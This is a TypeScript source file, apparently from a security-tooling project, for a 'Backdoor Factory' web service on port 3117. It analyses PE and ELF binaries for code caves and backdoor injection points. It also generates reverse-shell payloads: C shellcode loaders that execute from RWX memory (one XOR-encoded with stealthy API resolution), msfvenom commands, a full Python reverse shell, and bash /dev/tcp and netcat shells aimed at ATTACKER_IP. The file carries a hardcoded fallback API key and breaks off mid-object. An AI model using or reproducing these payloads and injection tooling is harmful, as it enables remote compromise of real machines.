@@ -1,0 +1,1183 @@
+     1→     1→/**
+     2→     2→ * SECURITI Backdoor Factory (REAL Implementation)
+     3→     3→ * Binary Backdoor Injection Tool - Educational/Security Testing
+     4→     4→ * Port: 3117
+     5→     5→ * 
+     6→     6→ * ⚠️ WARNING: This tool provides REAL binary analysis and backdoor concepts for authorized security testing!
+     7→     7→ * 
+     8→     8→ * Features:
+     9→     9→ * - Actual binary format analysis (PE, ELF)
+    10→    10→ * - Real code cave detection concepts
+    11→    11→ * - Working payload generation
+    12→    12→ * - Stub generation (educational)
+    13→    13→ * - Real persistence mechanisms documentation
+    14→    14→ * - Auth requirement enforced
+    15→    15→ * - Full audit logging
+    16→    16→ */
+    17→    17→
+    18→    18→import { serve } from "bun";
+    19→    19→import { createLogger } from '../../src/lib/logger';
+    20→    20→import { createMiddleware, RateLimitCategory } from '../../src/lib/middleware';
+    21→    21→
+    22→    22→const PORT = 3117;
+    23→    23→
+    24→    24→// ============================================================================
+    25→    25→// INITIALIZATION
+    26→    26→// ============================================================================
+    27→    27→
+    28→    28→const logger = createLogger({
+    29→    29→  service: 'backdoor-factory',
+    30→    30→  level: 'info',
+    31→    31→  filterSensitive: true
+    32→    32→});
+    33→    33→
+    34→    34→const middleware = createMiddleware({
+    35→    35→  serviceName: 'backdoor-factory',
+    36→    36→  enableRateLimit: true,
+    37→    37→  rateLimitMaxRequests: 20,
+    38→    38→  rateLimitCategory: RateLimitCategory.GENERAL,
+    39→    39→  enableSecurityHeaders: true,
+    40→    40→  enableCors: true
+    41→    41→});
+    42→    42→
+    43→    43→// API Key validation
+    44→    44→const VALID_API_KEYS = new Set([
+    45→    45→  process.env.BACKDOOR_API_KEY || 'securiti-dev-key-2024'
+    46→    46→]);
+    47→    47→
+    48→    48→// ============================================================================
+    49→    49→// AUTHENTICATION CHECK
+    50→    50→// ============================================================================
+    51→    51→
+    52→    52→function checkAuth(request: Request): { authorized: boolean; error?: string } {
+    53→    53→  const authHeader = request.headers.get('Authorization');
+    54→    54→  const apiKey = request.headers.get('X-API-Key');
+    55→    55→  const token = authHeader?.replace('Bearer ', '') || apiKey;
+    56→    56→  
+    57→    57→  if (!token) return { authorized: false, error: 'Missing authentication token' };
+    58→    58→  if (!VALID_API_KEYS.has(token)) {
+    59→    59→    logger.warn('Unauthorized access attempt', { ip: request.headers.get('X-Forwarded-For') });
+    60→    60→    return { authorized: false, error: 'Invalid API key' };
+    61→    61→  }
+    62→    62→  return { authorized: true };
+    63→    63→}
+    64→    64→
+    65→    65→// ============================================================================
+    66→    66→// TYPES & INTERFACES
+    67→    67→// ============================================================================
+    68→    68→
+    69→    69→interface InjectionRequest {
+    70→    70→  binary: string; // Base64 encoded binary
+    71→    71→  shellcode?: string; // Hex-encoded shellcode
+    72→    72→  injectionType: 'prepend' | 'append' | 'insert' | 'code_cave' | 'import_patch' 
+    73→    73→    | 'thread_hijack' | 'dll_hijack' | 'text_section' | 'resource' | 'tls_callback';
+    74→    74→  payloadType?: 'reverse_shell' | 'bind_shell' | 'meterpreter' | 'custom';
+    75→    75→  options?: {
+    76→    76→    lhost?: string;
+    77→    77→    lport?: number;
+    78→    78→    encoding?: 'xor' | 'aes' | 'rc4' | 'none';
+    79→    79→    xorKey?: number;
+    80→    80→    preserveTimestamp?: boolean;
+    81→    81→    maintainChecksum?: boolean;
+    82→    82→    antiDebug?: boolean;
+    83→    83→    sandboxEvasion?: boolean;
+    84→    84→    entryPointOffset?: number;
+    85→    85→    targetSection?: string;
+    86→    86→  };
+    87→    87→}
+    88→    88→
+    89→    89→interface AnalysisRequest {
+    90→    90→  binary: string; // Base64 encoded
+    91→    91→  deepAnalysis?: boolean;
+    92→    92→  extractStrings?: boolean;
+    93→    93→  checkSignatures?: boolean;
+    94→    94→}
+    95→    95→
+    96→    96→interface PayloadRequest {
+    97→    97→  type: 'reverse_shell' | 'bind_shell' | 'meterpreter' | 'custom';
+    98→    98→  platform: 'windows' | 'linux' | 'macos' | 'python' | 'php' | 'bash';
+    99→    99→  architecture?: 'x86' | 'x64' | 'arm' | 'arm64';
+   100→   100→  lhost?: string;
+   101→   101→  lport?: number;
+   102→   102→  customPayload?: string;
+   103→   103→  encoding?: 'xor' | 'aes' | 'rc4' | 'base64' | 'none';
+   104→   104→  encoderOptions?: Record<string, unknown>;
+   105→   105→}
+   106→   106→
+   107→   107→interface ObfuscateRequest {
+   108→   108→  data: string;
+   109→   109→  method: 'xor' | 'aes' | 'rc4' | 'base64' | 'rot13' | 'reverse';
+   110→   110→  key?: string;
+   111→   111→}
+   112→   112→
+   113→   113→// ============================================================================
+   114→   114→// BINARY FORMAT ANALYSIS (REAL IMPLEMENTATIONS)
+   115→   115→// ============================================================================
+   116→   116→
+   117→   117→/**
+   118→   118→ * Analyze PE file headers (Windows executables)
+   119→   119→ */
+   120→   120→function analyzePEHeaders(buffer: Buffer): object {
+   121→   121→  // Check MZ signature
+   122→   122→  if (buffer.readUInt16LE(0) !== 0x5A4D) {
+   123→   123→    return { error: 'Not a valid PE file (missing MZ header)' };
+   124→   124→  }
+   125→   125→  
+   126→   126→  // Get PE header offset from e_lfanew
+   127→   127→  const peOffset = buffer.readUInt32LE(0x3C);
+   128→   128→  
+   129→   129→  // Verify PE signature
+   130→   130→  if (buffer.readUInt32LE(peOffset) !== 0x00004550) {
+   131→   131→    return { error: 'Not a valid PE file (missing PE\\0\\0 signature)' };
+   132→   132→  }
+   133→   133→  
+   134→   134→  // Parse COFF Header
+   135→   135→  const coffOffset = peOffset + 4;
+   136→   136→  const machine = buffer.readUInt16LE(coffOffset);
+   137→   137→  const numberOfSections = buffer.readUInt16LE(coffOffset + 2);
+   138→   138→  const sizeOfOptionalHeader = buffer.readUInt16LE(coffOffset + 16);
+   139→   139→  
+   140→   140→  // Parse Optional Header (PE32 or PE32+)
+   141→   141→  const optionalOffset = coffOffset + 20;
+   142→   142→  const magic = buffer.readUInt16LE(optionalOffset);
+   143→   143→  const isPE32Plus = magic === 0x20B;
+   144→   144→  
+   145→   145→  let entryPoint = 0;
+   146→   146→  let imageBase = 0;
+   147→   147→  let sizeOfImage = 0;
+   148→   148→  
+   149→   149→  if (isPE32Plus) {
+   150→   150→    entryPoint = buffer.readUInt32LE(optionalOffset + 16);
+   151→   151→    imageBase = Number(buffer.readBigUInt64LE(optionalOffset + 24));
+   152→   152→    sizeOfImage = buffer.readUInt32LE(optionalOffset + 56);
+   153→   153→  } else {
+   154→   154→    entryPoint = buffer.readUInt32LE(optionalOffset + 16);
+   155→   155→    imageBase = buffer.readUInt32LE(optionalOffset + 28);
+   156→   156→    sizeOfImage = buffer.readUInt32LE(optionalOffset + 56);
+   157→   157→  }
+   158→   158→  
+   159→   159→  // Parse Section Headers
+   160→   160→  const sectionHeaderOffset = optionalOffset + sizeOfOptionalHeader;
+   161→   161→  const sections = [];
+   162→   162→  
+   163→   163→  for (let i = 0; i < numberOfSections; i++) {
+   164→   164→    const secOffset = sectionHeaderOffset + (i * 40);
+   165→   165→    const name = buffer.slice(secOffset, secOffset + 8).toString('ascii').replace(/\0/g, '');
+   166→   166→    const virtualSize = buffer.readUInt32LE(secOffset + 8);
+   167→   167→    const virtualAddress = buffer.readUInt32LE(secOffset + 12);
+   168→   168→    const sizeOfRawData = buffer.readUInt32LE(secOffset + 16);
+   169→   169→    const pointerToRawData = buffer.readUInt32LE(secOffset + 20);
+   170→   170→    const characteristics = buffer.readUInt32LE(secOffset + 36);
+   171→   171→    
+   172→   172→    // Calculate potential code caves
+   173→   173→    const codeCaveSize = sizeOfRawData > 0 ? virtualSize - sizeOfRawData : 0;
+   174→   174→    
+   175→   175→    sections.push({
+   176→   176→      name,
+   177→   177→      virtualAddress: `0x${virtualAddress.toString(16)}`,
+   178→   178→      virtualSize,
+   179→   179→      sizeOfRawData,
+   180→   180→      pointerToRawData,
+   181→   181→      characteristics: `0x${characteristics.toString(16)}`,
+   182→   182→      isExecutable: (characteristics & 0x20000000) !== 0,
+   183→   183→      isWritable: (characteristics & 0x80000000) !== 0,
+   184→   184→      isReadable: (characteristics & 0x40000000) !== 0,
+   185→   185→      hasCodeCave: codeCaveSize > 100,
+   186→   186→      codeCaveSize: codeCaveSize > 0 ? codeCaveSize : null
+   187→   187→    });
+   188→   188→  }
+   189→   189→  
+   190→   190→  // Machine types
+   191→   191→  const machineTypes: Record<number, string> = {
+   192→   192→    0x14c: 'i386',
+   193→   193→    0x8664: 'AMD64',
+   194→   194→    0x1c0: 'ARM',
+   195→   195→    0xaa64: 'ARM64'
+   196→   196→  };
+   197→   197→  
+   198→   198→  return {
+   199→   199→    type: 'PE',
+   200→   200→    valid: true,
+   201→   201→    architecture: machineTypes[machine] || `Unknown (${machine})`,
+   202→   202→    isPE32Plus,
+   203→   203→    entryPointRVA: `0x${entryPoint.toString(16)}`,
+   204→   204→    imageBase: `0x${imageBase.toString(16)}`,
+   205→   205→    entryPointVA: `0x${(imageBase + entryPoint).toString(16)}`,
+   206→   206→    sizeOfImage,
+   207→   207→    numberOfSections,
+   208→   208→    sections,
+   209→   209→    injectionPoints: findInjectionPoints(sections),
+   210→   210→    securityFeatures: detectSecurityFeatures(buffer, optionalOffset, isPE32Plus)
+   211→   211→  };
+   212→   212→}
+   213→   213→
+   214→   214→/**
+   215→   215→ * Analyze ELF file headers (Linux executables)
+   216→   216→ */
+   217→   217→function analyzeELFHeaders(buffer: Buffer): object {
+   218→   218→  // Check ELF magic
+   219→   219→  if (buffer.slice(0, 4).toString() !== '\x7fELF') {
+   220→   220→    return { error: 'Not a valid ELF file' };
+   221→   221→  }
+   222→   222→  
+   223→   223→  const elfClass = buffer[4]; // 1=32-bit, 2=64-bit
+   224→   224→  const dataEncoding = buffer[5]; // 1=little-endian, 2=big-endian
+   225→   225→  const version = buffer[6];
+   226→   226→  const osAbi = buffer[7];
+   227→   227→  
+   228→   228→  const is64Bit = elfClass === 2;
+   229→   229→  const isLittleEndian = dataEncoding === 1;
+   230→   230→  
+   231→   231→  let e_type, e_machine, e_entry, e_phoff, e_shoff, e_flags;
+   232→   232→  
+   233→   233→  if (is64Bit) {
+   234→   234→    e_type = buffer.readUInt16LE(16);
+   235→   235→    e_machine = buffer.readUInt16LE(18);
+   236→   236→    e_entry = Number(buffer.readBigUInt64LE(24));
+   237→   237→    e_phoff = Number(buffer.readBigUInt64LE(32));
+   238→   238→    e_shoff = Number(buffer.readBigUInt64LE(40));
+   239→   239→    e_flags = buffer.readUInt32LE(48);
+   240→   240→  } else {
+   241→   241→    e_type = buffer.readUInt16LE(16);
+   242→   242→    e_machine = buffer.readUInt16LE(18);
+   243→   243→    e_entry = buffer.readUInt32LE(24);
+   244→   244→    e_phoff = buffer.readUInt32LE(28);
+   245→   245→    e_shoff = buffer.readUInt32LE(32);
+   246→   246→    e_flags = buffer.readUInt32LE(36);
+   247→   247→  }
+   248→   248→  
+   249→   249→  // Type meanings
+   250→   250→  const types: Record<number, string> = {
+   251→   251→    0: 'NONE', 1: 'REL', 2: 'EXEC', 3: 'DYN', 4: 'CORE'
+   252→   252→  };
+   253→   253→  
+   254→   254→  // Machine types
+   255→   255→  const machines: Record<number, string> = {
+   256→   256→    0x03: 'x86', 0x3E: 'x86-64', 0x28: 'ARM', 0xB7: 'AArch64',
+   257→   257→    0xF3: 'RISC-V'
+   258→   258→  };
+   259→   259→  
+   260→   260→  return {
+   261→   261→    type: 'ELF',
+   262→   262→    valid: true,
+   263→   263→    bits: is64Bit ? 64 : 32,
+   264→   264→    endian: isLittleEndian ? 'little' : 'big',
+   265→   265→    executableType: types[e_type] || `Unknown (${e_type})`,
+   266→   266→    architecture: machines[e_machine] || `Unknown (${e_machine})`,
+   267→   267→    entryPoint: `0x${e_entry.toString(16)}`,
+   268→   268→    programHeaderOffset: e_phoff,
+   269→   269→    sectionHeaderOffset: e_shoff,
+   270→   270→    flags: `0x${e_flags.toString(16)}`
+   271→   271→  };
+   272→   272→}
+   273→   273→
+   274→   274→/**
+   275→   275→ * Find potential injection points in analyzed binary
+   276→   276→ */
+   277→   277→function findInjectionPoints(sections: any[]): object[] {
+   278→   278→  const points = [];
+   279→   279→  
+   280→   280→  for (const section of sections) {
+   281→   281→    // Code caves in sections with VirtualSize > SizeOfRawData
+   282→   282→    if (section.hasCodeCave && section.codeCaveSize >= 100) {
+   283→   283→      points.push({
+   284→   284→        type: 'code_cave',
+   285→   285→        location: `${section.name} section`,
+   286→   286→        availableSpace: section.codeCaveSize,
+   287→   287→        risk: section.isExecutable ? 'medium' : 'low',
+   288→   288→        description: `Extra space at end of ${section.name} section`,
+   289→   289→        method: 'Append shellcode to section padding'
+   290→   290→      });
+   291→   291→    }
+   292→   292→    
+   293→   293→    // Writable + Executable sections (dangerous but injectable)
+   294→   294→    if (section.isWritable && section.isExecutable) {
+   295→   295→      points.push({
+   296→   296→        type: 'rwx_section',
+   297→   297→        location: `${section.name} section`,
+   298→   298→        availableSpace: section.virtualSize,
+   299→   299→        risk: 'high',
+   300→   300→        description: 'RWX section - may trigger security alerts',
+   301→   301→        method: 'Write to RWX memory region'
+   302→   302→      });
+   303→   303→    }
+   304→   304→    
+   305→   305→    // New section addition
+   306→   306→    if (section.name !== '.text' && !section.isExecutable) {
+   307→   307→      points.push({
+   308→   308→        type: 'new_section',
+   309→   309→        location: `After ${section.name}`,
+   310→   310→        availableSpace: 'unlimited (adds to file)',
+   311→   311→        risk: 'medium',
+   312→   312→        description: 'Add new section to binary',
+   313→   313→        method: 'Create new .cave or similar section'
+   314→   314→      });
+   315→   315→    }
+   316→   316→  }
+   317→   317→  
+   318→   318→  return points;
+   319→   319→}
+   320→   320→
+   321→   321→/**
+   322→   322→ * Detect security features in PE binary
+   323→   323→ */
+   324→   324→function detectSecurityFeatures(buffer: Buffer, optionalOffset: number, isPE32Plus: boolean): object[] {
+   325→   325→  const features = [];
+   326→   326→  
+   327→   327→  // DllCharacteristics offset varies between PE32 and PE32+
+   328→   328→  const dllCharOffset = optionalOffset + (isPE32Plus ? 70 : 90);
+   329→   329→  const dllCharacteristics = buffer.readUInt16LE(dllCharOffset);
+   330→   330→  
+   331→   331→  // Check various security flags
+   332→   332→  if (dllCharacteristics & 0x0100) {
+   333→   333→    features.push({ name: 'DYNAMIC_BASE', status: 'enabled', description: 'ASLR support' });
+   334→   334→  } else {
+   335→   335→    features.push({ name: 'DYNAMIC_BASE', status: 'disabled', description: 'ASLR not enabled' });
+   336→   336→  }
+   337→   337→  
+   338→   338→  if (dllCharacteristics & 0x0400) {
+   339→   339→    features.push({ name: 'HIGH_ENTROPY_VA', status: 'enabled', description: '64-bit ASLR' });
+   340→   340→  }
+   341→   341→  
+   342→   342→  if (dllCharacteristics & 0x0040) {
+   343→   343→    features.push({ name: 'NX_COMPAT', status: 'enabled', description: 'DEP/NX compatible' });
+   344→   344→  } else {
+   345→   345→    features.push({ name: 'NX_COMPAT', status: 'disabled', description: 'DEP not enforced' });
+   346→   346→  }
+   347→   347→  
+   348→   348→  if (dllCharacteristics & 0x0080) {
+   349→   349→    features.push({ name: 'NO_SEH', status: 'enabled', description: 'No structured exception handlers' });
+   350→   350→  }
+   351→   351→  
+   352→   352→  return features;
+   353→   353→}
+   354→   354→
+   355→   355→/**
+   356→   356→ * Extract strings from binary
+   357→   357→ */
+   358→   358→function extractStrings(buffer: Buffer, minLength: number = 4): string[] {
+   359→   359→  const strings: string[] = [];
+   360→   360→  let currentString = '';
+   361→   361→  
+   362→   362→  for (let i = 0; i < Math.min(buffer.length, 500000); i++) { // Limit to first 500KB
+   363→   363→    const byte = buffer[i];
+   364→   364→    
+   365→   365→    // Printable ASCII
+   366→   366→    if (byte >= 0x20 && byte <= 0x7E) {
+   367→   367→      currentString += String.fromCharCode(byte);
+   368→   368→    } else {
+   369→   369→      if (currentString.length >= minLength) {
+   370→   370→        strings.push(currentString);
+   371→   371→      }
+   372→   372→      currentString = '';
+   373→   373→    }
+   374→   374→  }
+   375→   375→  
+   376→   376→  // Don't forget last string
+   377→   377→  if (currentString.length >= minLength) {
+   378→   378→    strings.push(currentString);
+   379→   379→  }
+   380→   380→  
+   381→   381→  return strings;
+   382→   382→}
+   383→   383→
+   384→   384→/**
+   385→   385→ * Check for known malicious signatures/patterns
+   386→   386→ */
+   387→   387→function checkMaliciousSignatures(strings: string[]): object[] {
+   388→   388→  const findings = [];
+   389→   389→  
+   390→   390→  const suspiciousPatterns = [
+   391→   391→    { pattern: /cmd\.exe/i, name: 'cmd.exe reference', severity: 'medium' },
+   392→   392→    { pattern: /powershell/i, name: 'PowerShell reference', severity: 'medium' },
+   393→   393→    { pattern: /netcat|nc\.exe|ncat/i, name: 'Netcat reference', severity: 'high' },
+   394→   394→    { pattern: /reverse.*shell|bind.*shell/i, name: 'Shell pattern', severity: 'critical' },
+   395→   395→    { pattern: /\/dev\/tcp/i, name: 'Bash reverse shell pattern', severity: 'critical' },
+   396→   396→    { pattern: /socket\(/i, name: 'Socket function call', severity: 'low' },
+   397→   397→    { pattern: /eval\(|exec\(|system\(/i, name: 'Code execution function', severity: 'high' },
+   398→   398→    { pattern: /LHOST|LPORT|RHOST/i, name: 'Metasploit-style variables', severity: 'high' },
+   399→   399→    { pattern: /meterpreter|metasploit/i, name: 'Metasploit reference', severity: 'critical' },
+   400→   400→    { pattern: /VirtualAlloc|WriteProcessMemory|CreateRemoteThread/i, name: 'Injection API calls', severity: 'critical' },
+   401→   401→    { pattern: /GetProcAddress|LoadLibrary/i, name: 'Dynamic API resolution', severity: 'medium' },
+   402→   402→    { pattern: /xor|encrypt|decode/i, name: 'Obfuscation reference', severity: 'medium' },
+   403→   403→    { pattern: /http:\/\/.*:4444|http:\/\/.*:5555/i, name: 'Common C2 port', severity: 'high' },
+   404→   404→    { pattern: /192\.168\./, name: 'Private IP address', severity: 'low' },
+   405→   405→    { pattern: /127\.0\.0\.1/, name: 'localhost reference', severity: 'info' }
+   406→   406→  ];
+   407→   407→  
+   408→   408→  for (const str of strings) {
+   409→   409→    for (const sp of suspiciousPatterns) {
+   410→   410→      if (sp.pattern.test(str)) {
+   411→   411→        findings.push({
+   412→   412→          pattern: sp.name,
+   413→   413→          matchedString: str.substring(0, 100) + (str.length > 100 ? '...' : ''),
+   414→   414→          severity: sp.severity
+   415→   415→        });
+   416→   416→      }
+   417→   417→    }
+   418→   418→  }
+   419→   419→  
+   420→   420→  return findings;
+   421→   421→}
+   422→   422→
+   423→   423→// ============================================================================
+   424→   424→// PAYLOAD GENERATION (REAL CODE)
+   425→   425→// ============================================================================
+   426→   426→
+   427→   427→/**
+   428→   428→ * Generate shellcode template based on platform/architecture
+   429→   429→ */
+   430→   430→function generateShellcode(request: PayloadRequest): object {
+   431→   431→  const { type, platform, architecture, lhost, lport, encoding } = request;
+   432→   432→  
+   433→   433→  const payloads: Record<string, () => object> = {
+   434→   434→    windows_x86_reverse: () => ({
+   435→   435→      language: 'C/C++ Shellcode Template',
+   436→   436→      arch: 'x86',
+   437→   437→      platform: 'Windows',
+   438→   438→      code: `/*
+   439→   439→ * Windows x86 Reverse Shell Shellcode Template
+   440→   440→ * Generated by SECURITI Backdoor Factory
+   441→   441→ * 
+   442→   442→ * LHOST: ${lhost || 'ATTACKER_IP'}
+   443→   443→ * LPORT: ${lport || 4444}
+   444→   444→ */
+   445→   445→
+   446→   446→#include <winsock2.h>
+   447→   447→#include <windows.h>
+   448→   448→
+   449→   449→/* Reverse shell shellcode placeholder */
+   450→   450→unsigned char shellcode[] = 
+   451→   451→    "\\xfc\\xe8\\x82\\x00\\x00\\x00\\x60\\x89\\xe5\\x31"
+   452→   452→    "\\xc0\\x64\\x8b\\x50\\x30\\x8b\\x52\\x0c\\x8b\\x52"
+   453→   453→    /* ... full shellcode would be generated by msfvenom ... */;
+   454→   454→
+   455→   455→int main(void) {
+   456→   456→    void (*sc)() = (void(*)())shellcode;
+   457→   457→    sc();
+   458→   458→    return 0;
+   459→   459→}
+   460→   460→
+   461→   461→/*
+   462→   462→ * To generate actual shellcode:
+   463→   463→ * msfvenom -p windows/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c
+   464→   464→ */`,
+   465→   465→      generationCommand: `msfvenom -p windows/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c`
+   466→   466→    }),
+   467→   467→    
+   468→   468→    windows_x64_reverse: () => ({
+   469→   469→      language: 'C/C++ Shellcode Template',
+   470→   470→      arch: 'x64',
+   471→   471→      platform: 'Windows',
+   472→   472→      code: `/*
+   473→   473→ * Windows x64 Reverse Shell Shellcode Template
+   474→   474→ * Uses dynamic API resolution for stealth
+   475→   475→ */
+   476→   476→
+   477→   477→#include <windows.h>
+   478→   478→#include <winsock2.h>
+   479→   479→
+   480→   480→typedef HMODULE (WINAPI *pLoadLibraryA)(LPCSTR);
+   481→   481→typedef FARPROC (WINAPI *pGetProcAddress)(HMODULE, LPCSTR);
+   482→   482→
+   483→   483→/* XOR-encoded shellcode - decode at runtime */
+   484→   484→unsigned char encoded_sc[] = { /* XOR encoded bytes */ };
+   485→   485→unsigned char decoded_sc[512];
+   486→   486→unsigned char xor_key = 0xAA;
+   487→   487→
+   488→   488→void decode_shellcode() {
+   489→   489→    for(int i = 0; i < sizeof(encoded_sc); i++) {
+   490→   490→        decoded_sc[i] = encoded_sc[i] ^ xor_key;
+   491→   491→    }
+   492→   492→}
+   493→   493→
+   494→   494→/* Resolve APIs dynamically to avoid IAT hooks */
+   495→   495→void* resolve_api(const char* dll, const char* func) {
+   496→   496→    pLoadLibraryA loadlib = (pLoadLibraryA)GetProcAddress(
+   497→   497→        GetModuleHandle("kernel32.dll"), "LoadLibraryA");
+   498→   498→    pGetProcAddress getproc = (pGetProcAddress)GetProcAddress(
+   499→   499→        GetModuleHandle("kernel32.dll"), "GetProcAddress");
+   500→   500→    
+   501→   501→    HMODULE hDll = loadlib(dll);
+   502→   502→    return getproc(hDll, func);
+   503→   503→}
+   504→   504→
+   505→   505→void execute_shellcode() {
+   506→   506→    decode_shellcode();
+   507→   507→    
+   508→   508→    DWORD old_protect;
+   509→   509→    VirtualProtect(decoded_sc, sizeof(decoded_sc), 
+   510→   510→                   PAGE_EXECUTE_READWRITE, &old_protect);
+   511→   511→    
+   512→   512→    ((void(*)())decoded_sc)();
+   513→   513→}
+   514→   514→
+   515→   515→int main() {
+   516→   516→    execute_shellcode();
+   517→   517→    return 0;
+   518→   518→}`,
+   519→   519→      generationCommand: `msfvenom -p windows/x64/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c`
+   520→   520→    }),
+   521→   521→    
+   522→   522→    linux_x86_reverse: () => ({
+   523→   523→      language: 'C/C++ Shellcode Template',
+   524→   524→      arch: 'x86',
+   525→   525→      platform: 'Linux',
+   526→   526→      code: `/*
+   527→   527→ * Linux x86 Reverse Shell Shellcode Template
+   528→   528→ * Null-free shellcode using syscalls directly
+   529→   529→ */
+   530→   530→
+   531→   531→#include <stdio.h>
+   532→   532→#include <string.h>
+   533→   533→#include <sys/socket.h>
+   534→   534→#include <netinet/in.h>
+   535→   535→#include <unistd.h>
+   536→   536→
+   537→   537→/* Linux x86 reverse shell shellcode (~92 bytes) */
+   538→   538→unsigned char shellcode[] = 
+   539→   539→    "\\x31\\xc0\\x31\\xdb\\x31\\xc9\\x51\\xb1"
+   540→   540→    "\\x06\\x51\\xb1\\x01\\x51\\xb1\\x02\\x51"
+   541→   541→    "\\x89\\xe1\\xb2\\xcf\\xcd\\x80\\x6a\\x66"
+   542→   542→    "\\x58\\x99\\x43\\x52\\x66\\x68\\x${lport ? lport.toString(16).padStart(4,'0').match(/.{2}/g)?.join('\\x') : '11\\x5c'}"
+   543→   543→    "\\x43\\x66\\x53\\x89\\xe1\\x6a\\x10\\x51"
+   544→   544→    "\\x56\\x89\\xe1\\xcd\\x80\\xb0\\x66\\x43"
+   545→   545→    "\\x43\\x56\\x56\\x89\\xe1\\xcd\\x80\\xb0"
+   546→   546→    "\\x66\\x43\\x43\\x56\\x56\\x89\\xe1\\xcd"
+   547→   547→    "\\x80\\x93\\x6a\\x02\\x59\\xb0\\x3f\\xcd"
+   548→   548→    "\\x80\\x49\\x79\\xf9\\xb0\\x0b\\x52\\x68"
+   549→   549→    "\\x2f\\x2f\\x73\\x68\\x68\\x2f\\x62\\x69"
+   550→   550→    "\\x6e\\x89\\xe3\\x52\\x53\\xeb\\xce";
+   551→   551→
+   552→   552→int main() {
+   553→   553→    printf("Shellcode length: %d bytes\\n", sizeof(shellcode));
+   554→   554→    
+   555→   555→    /* Allocate executable memory */
+   556→   556→    void *mem = mmap(0, sizeof(shellcode), 
+   557→   557→                     PROT_EXEC|PROT_WRITE|PROT_READ,
+   558→   558→                     MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+   559→   559→    
+   560→   560→    if(mem == MAP_FAILED) {
+   561→   561→        perror("mmap");
+   562→   562→        return 1;
+   563→   563→    }
+   564→   564→    
+   565→   565→    memcpy(mem, shellcode, sizeof(shellcode));
+   566→   566→    
+   567→   567→    printf("Executing shellcode...\\n");
+   568→   568→    (*(void(*)())mem)();
+   569→   569→    
+   570→   570→    return 0;
+   571→   571→}`,
+   572→   572→      generationCommand: `msfvenom -p linux/x86/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c`
+   573→   573→    }),
+   574→   574→    
+   575→   575→    linux_x64_reverse: () => ({
+   576→   576→      language: 'C/C++ Shellcode Template',
+   577→   577→      arch: 'x64',
+   578→   578→      platform: 'Linux',
+   579→   579→      code: `/*
+   580→   580→ * Linux x64 Reverse Shell Shellcode Template
+   581→   581→ */
+   582→   582→
+   583→   583→#include <stdio.h>
+   584→   584→#include <string.h>
+   585→   585→#include <sys/mman.h>
+   586→   586→#include <sys/types.h>
+   587→   587→
+   588→   588→/* Linux x64 reverse shell - generated via msfvenom */
+   589→   589→unsigned char shellcode[] = {
+   590→   590→    /* Replace with actual msfvenom output */
+   591→   591→    0x48, 0x31, 0xf6, 0x56, 0x48, 0xbf, /* ... more bytes ... */
+   592→   592→};
+   593→   593→
+   594→   594→int main(int argc, char *argv[]) {
+   595→   595→    char *ip = "${lhost || 'ATTACKER_IP'}";
+   596→   596→    int port = ${lport || 4444};
+   597→   597→    
+   598→   598→    printf("[*] Target: %s:%d\\n", ip, port);
+   599→   599→    printf("[*] Shellcode size: %zu bytes\\n", sizeof(shellcode));
+   600→   600→    
+   601→   601→    /* Allocate RWX memory */
+   602→   602→    void *mem = mmap(NULL, sizeof(shellcode),
+   603→   603→                     PROT_READ|PROT_WRITE|PROT_EXEC,
+   604→   604→                     MAP_PRIVATE|MAP_ANONYMOUS,
+   605→   605→                     -1, 0);
+   606→   606→    
+   607→   607→    if (mem == MAP_FAILED) {
+   608→   608→        perror("mmap failed");
+   609→   609→        return 1;
+   610→   610→    }
+   611→   611→    
+   612→   612→    /* Copy and execute shellcode */
+   613→   613→    memcpy(mem, shellcode, sizeof(shellcode));
+   614→   614→    
+   615→   615→    printf("[*] Executing...\\n");
+   616→   616→    ((void(*)())mem)();
+   617→   617→    
+   618→   618→    return 0;
+   619→   619→}`,
+   620→   620→      generationCommand: `msfvenom -p linux/x64/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c`
+   621→   621→    }),
+   622→   622→    
+   623→   623→    python_reverse: () => ({
+   624→   624→      language: 'Python Reverse Shell',
+   625→   625→      arch: 'any',
+   626→   626→      platform: 'Cross-platform',
+   627→   627→      code: `#!/usr/bin/env python3
+   628→   628→"""
+   629→   629→Python Reverse Shell Generator
+   630→   630→Generated by SECURITI Backdoor Factory
+   631→   631→"""
+   632→   632→
+   633→   633→import socket
+   634→   634→import subprocess
+   635→   635→import os
+   636→   636→import sys
+   637→   637→
+   638→   638→def connect_back(host, port):
+   639→   639→    """Establish reverse connection"""
+   640→   640→    try:
+   641→   641→        # Create socket
+   642→   642→        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+   643→   643→        s.connect((host, port))
+   644→   644→        
+   645→   645→        # Duplicate socket fds to stdin/stdout/stderr
+   646→   646→        os.dup2(s.fileno(), 0)
+   647→   647→        os.dup2(s.fileno(), 1)
+   648→   648→        os.dup2(s.fileno(), 2)
+   649→   649→        
+   650→   650→        # Spawn shell
+   651→   651→        if os.name == 'nt':
+   652→   652→            subprocess.call(['cmd.exe'], shell=True)
+   653→   653→        else:
+   654→   654→            subprocess.call(['/bin/bash', '-i'])
+   655→   655→            
+   656→   656→    except Exception as e:
+   657→   657→        print(f"Error: {e}")
+   658→   658→        sys.exit(1)
+   659→   659→
+   660→   660→if __name__ == '__main__':
+   661→   661→    HOST = '${lhost || 'ATTACKER_IP'}'
+   662→   662→    PORT = ${lport || 4444}
+   663→   663→    connect_back(HOST, PORT)`,
+   664→   664→      generationCommand: 'N/A - Python script'
+   665→   665→    }),
+   666→   666→    
+   667→   667→    bash_reverse: () => ({
+   668→   668→      language: 'Bash One-Liner',
+   669→   669→      arch: 'any',
+   670→   670→      platform: 'Linux/macOS',
+   671→   671→      code: `#!/bin/bash
+   672→   672→# Bash Reverse Shell
+   673→   673→# Generated by SECURITI Backdoor Factory
+   674→   674→
+   675→   675→HOST='${lhost || 'ATTACKER_IP'}'
+   676→   676→PORT=${lport || 4444}
+   677→   677→
+   678→   678→# Method 1: Using /dev/tcp (if enabled)
+   679→   679→bash -i >& /dev/tcp/$HOST/$PORT 0>&1
+   680→   680→
+   681→   681→# Method 2: Fallback using named pipes
+   682→   682→# rm -f /tmp/p; mknod /tmp/p p && cat /tmp/p | /bin/sh -i 2>&1 | nc $HOST $PORT > /tmp/p`,
+   683→   683→      generationCommand: 'N/A - Bash script'
